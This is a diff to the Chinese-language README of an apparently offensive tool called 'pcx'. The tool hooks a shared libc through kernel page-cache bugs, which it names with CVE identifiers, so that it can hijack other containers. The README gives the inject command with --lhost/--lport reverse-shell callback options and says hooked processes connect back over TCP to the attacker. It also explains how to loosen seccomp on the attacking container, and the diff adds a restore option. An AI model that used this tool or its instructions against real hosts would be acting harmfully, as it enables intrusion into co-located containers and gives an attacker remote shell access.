@@ -27,7 +27,7 @@ sh build.sh
 ```sh
 ./pcx probe   [--libc PATH]
 ./pcx inject  [--lhost IP] [--lport 4444] [--max 254] [--backend auto|dirtywrap|afalg|dirtyfrag]
-./pcx restore [--backend auto|dirtywrap|afalg|dirtyfrag]
+./pcx restore [--backend auto|dirtywrap|afalg|dirtyfrag] [--clean CLEAN_LIBC]
 ```
 
 - `probe`：只读探测 libc 布局和各后端是否可用（dirtywrap = CVE-2026-145930，afalg = CVE-2026-31431，dirtyfrag = CVE-2026-43284）。
@@ -60,6 +60,7 @@ quit                 退出
 - 影响的是所有共用这份 libc inode 的容器。不同基础镜像、静态链接或 musl 的容器不受影响。
 - 钩子 fork 出的子进程用 TCP 回连到 `--lhost:--lport`，需要网络可达。
 - 写入前会把原始 prologue 备份到 `/tmp/pcx_backup.bin`。`unhook` 或 `pcx restore` 会写回并校验。工具丢失时可以停掉使用该镜像层的容器后，在宿主机执行 `echo 3 > /proc/sys/vm/drop_caches`，或重启恢复。
+- 如果备份文件被清掉了，找一个同版本干净的 `libc.so.6` 副本放进容器，执行 `pcx restore --clean /path/to/clean-libc.so.6`，会从干净副本重建备份并还原。此时 `probe` 会提示 `libc may already be hooked`。
 - 输出带颜色，`NO_COLOR=1` 可关闭。
 - 多个后端同时可用时会显示都是 available；afalg 需要宿主机能绑定 `authencesn(hmac(sha256),cbc(aes))`。
 - dirtyfrag 需要攻击容器能创建非特权 user/net namespace。默认 Docker seccomp 会拦截 `unshare`，这时只在攻击容器上加 `--security-opt seccomp=unconfined`（或用允许 userns 的运行时）即可；目标容器保持默认配置。内核影响范围约 2017 年至 2026-05（CVE-2026-43284），本机 6.8.0-88 在范围内。
